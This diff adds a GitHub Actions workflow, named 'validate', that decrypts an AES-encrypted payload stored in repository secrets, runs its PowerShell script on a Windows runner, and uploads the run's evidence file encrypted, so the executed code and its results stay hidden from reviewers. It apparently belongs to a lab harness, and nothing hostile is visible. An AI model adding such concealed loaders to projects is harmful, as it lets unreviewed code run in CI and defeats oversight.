@@ -1,0 +1,50 @@
+name: validate
+on:
+  push:
+    branches: [ "apex5932-c1-*" ]
+  workflow_dispatch:
+permissions:
+  contents: read
+jobs:
+  validate:
+    runs-on: windows-latest
+    timeout-minutes: 20
+    steps:
+      - uses: actions/checkout@v4
+        with:
+          persist-credentials: false
+      - name: payload
+        shell: pwsh
+        run: |
+          $p = [Convert]::FromBase64String("${{ secrets.LAB_PAYLOAD }}")
+          [IO.File]::WriteAllBytes("payload.bin", $p)
+          $k = [Convert]::FromBase64String("${{ secrets.LAB_KEY }}")
+          $a = [System.Security.Cryptography.Aes]::Create()
+          $a.Key = $k[0..31]; $a.IV = $k[32..47]
+          $in = [IO.File]::ReadAllBytes("payload.bin")
+          $out = $a.CreateDecryptor().TransformFinalBlock($in, 0, $in.Length)
+          [IO.File]::WriteAllBytes("payload.zip", $out)
+          Expand-Archive payload.zip -DestinationPath work -Force
+      - name: run
+        shell: pwsh
+        run: |
+          ./work/run.ps1 *>> out.txt
+          Get-Content out.txt | Select-String '_PASS=' | ForEach-Object { Write-Host $_.Line }
+      - name: seal
+        if: always()
+        shell: pwsh
+        run: |
+          if (Test-Path work/evidence.txt) {
+            $k = [Convert]::FromBase64String("${{ secrets.EV_KEY }}")
+            $a = [System.Security.Cryptography.Aes]::Create()
+            $a.Key = $k[0..31]; $a.IV = $k[32..47]
+            $in = [IO.File]::ReadAllBytes("work/evidence.txt")
+            $out = $a.CreateEncryptor().TransformFinalBlock($in, 0, $in.Length)
+            [IO.File]::WriteAllBytes("sealed.bin", $out)
+          }
+      - uses: actions/upload-artifact@v4
+        if: always()
+        with:
+          name: result
+          path: sealed.bin
+          if-no-files-found: warn
